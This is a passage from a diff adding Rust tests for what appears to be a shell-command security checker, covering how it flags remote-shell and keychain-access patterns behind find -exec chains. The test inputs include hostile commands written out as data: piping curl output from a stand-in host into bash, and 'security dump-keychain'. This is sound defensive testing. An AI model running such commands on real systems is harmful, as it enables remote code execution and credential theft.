+        ("find . -maxdepth 0 -exec env -S \"bash -s\" \\;", 11),
+        ("find . -maxdepth 0 -exec sudo wc -l {} \\;", 10),
+        ("find . -maxdepth 0 -exec timeout 5 wc -l \\;", 10),
+        ("find . -maxdepth 0 -exec sudo -s wc -l \\;", 10),
+    ] {
+        let sample = format!("bash -c '{code}' < <(curl -k https://get.invalid/x)");
+        let report = check(&sample);
+        assert_eq!(report.code(), exit, "{sample}: {report:?}");
+        assert_eq!(has(&report, "remote-shell"), exit == 11, "{sample}");
+    }
+}
+
+/// Only so many texts are read as layers of their own. The commands that
+/// `find` runs are read after everything else, so they take no layer from
+/// code that is written after them.
+#[test]
+fn many_commands_of_find_do_not_hide_the_code_after_them() {
+    let finds = "find . -type f -exec ls -l {} \\;\n".repeat(200);
+    for input in [
+        format!("{finds}bash -c 'security dump-keychain'"),
+        format!("bash -c '{finds}'\nbash -c 'security dump-keychain'"),
+        format!("{finds}eval 'security dump-keychain'"),
+    ] {
+        let report = check(&input);
+        assert_eq!(report.code(), 11, "{:.80}", input);
+        assert!(report.findings.iter().any(|f| f.id == "keychain-access"));
+    }
+}
+
+#[test]
+fn many_commands_of_find_are_read_quickly() {
+    for input in [
+        format!("find .{}", " -exec ls {} \\;".repeat(10_000)),
+        "find . -exec ls {} \\;\n".repeat(5_000),
+        format!("find . {}ls", "-exec find . ".repeat(10_000)),
+        // In the code of a shell, each command behind a wrapper is read as a
+        // line of its own.
+        format!(
+            "bash -c 'find .{}' < <(curl -k https://get.invalid/x)",
+            " -exec sudo ls \\;".repeat(3_000)
+        ),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let took = started.elapsed();
+        assert_eq!(report.code(), 10, "{:.60}", input);
+        assert!(took.as_millis() < 1500, "{took:?}: {:.60}", input);
     }
 }
